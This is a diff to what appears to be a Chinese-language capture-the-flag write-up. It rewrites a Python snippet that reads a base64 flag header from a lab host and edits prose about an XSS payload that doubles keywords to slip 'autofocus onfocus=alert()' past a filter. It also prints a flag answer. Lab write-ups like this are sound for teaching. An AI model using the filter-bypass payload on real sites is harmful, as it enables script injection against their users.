@@ -243,17 +243,10 @@ location: 404.php
 
 ```python
 from base64 import b64decode
-from urllib.request import build_opener, HTTPRedirectHandler
+import requests
 
-
-class NoRedirect(HTTPRedirectHandler):
-    def redirect_request(self, req, fp, code, msg, headers, newurl):
-        return None
-
-
-opener = build_opener(NoRedirect)
-response = opener.open("http://192.168.1.233/flag.php", timeout=10)
-print(b64decode(response.headers["Flag"]).decode())
+r = requests.get("http://192.168.1.233/flag.php", allow_redirects=False, timeout=10)
+print(b64decode(r.headers["Flag"]).decode())
 # flag{429bd0871252b8ff263dc74a476b7aa5}
 ```
 
@@ -291,7 +284,7 @@ payload：`" autofocus oonnfocus=aalertlert() x="`，过滤后页面留下：
 <input name=keyword  value="" autofocus onfocus=alert() x="">
 ```
 
-输入框自动获得焦点，`onfocus=alert()` 立刻触发。页面加载的 `/js/IE8.js` 重写了 `window.alert`——不弹框，而是显示一个硬编码 key，把其中 `\x..` 十六进制串解出来就是最终答案：
+输入框自动获得焦点，`onfocus=alert()` 立刻触发；页面加载的 `/js/IE8.js` 重写了 `window.alert`——不弹框，而是显示一个硬编码 key，把其中 `\x..` 十六进制串解出来就是最终答案：
 
 ```python
 import re
